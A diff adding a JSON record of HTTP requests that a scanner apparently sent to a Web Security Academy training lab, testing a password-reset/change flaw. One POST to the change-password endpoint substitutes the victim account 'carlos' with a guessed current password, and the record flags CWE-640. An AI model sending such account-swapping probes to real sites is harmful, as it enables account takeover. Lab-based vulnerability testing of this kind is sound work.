@@ -1,0 +1,104 @@
+{
+ "key": "reset-brute-change",
+ "family": "password_reset",
+ "captured_at": "2026-12-14T21:16:30+0700",
+ "ca": [
+  {
+   "id": "doi_mat_khau_username_khac",
+   "loai": "tx",
+   "mong_doi": [
+    "Password reset trusts client-supplied account identifier"
+   ],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0a13005804ba2ab48412b96500f0006e.web-security-academy.net/my-account/change-password",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "87",
+       "Content-Type": "application/x-www-form-urlencoded",
+       "Host": "0a13005804ba2ab48412b96500f0006e.web-security-academy.net"
+      },
+      "body": "username=carlos&current-password=not-the-password&new-password-1=aaa&new-password-2=bbb"
+     },
+     "response": {
+      "status_code": 200,
+      "length": 3984,
+      "location": null
+     }
+    }
+   ],
+   "findings": [
+    {
+     "weakness": "Password reset trusts client-supplied account identifier",
+     "cwe": "CWE-640",
+     "severity": "medium",
+     "confidence": 0.4
+    }
+   ]
+  },
+  {
+   "id": "trang_tai_khoan",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0a13005804ba2ab48412b96500f0006e.web-security-academy.net/my-account?id=wiener",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Host": "0a13005804ba2ab48412b96500f0006e.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 3976,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  },
+  {
+   "id": "form_dang_nhap",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0a13005804ba2ab48412b96500f0006e.web-security-academy.net/login",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Host": "0a13005804ba2ab48412b96500f0006e.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 3169,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  }
+ ]
+}
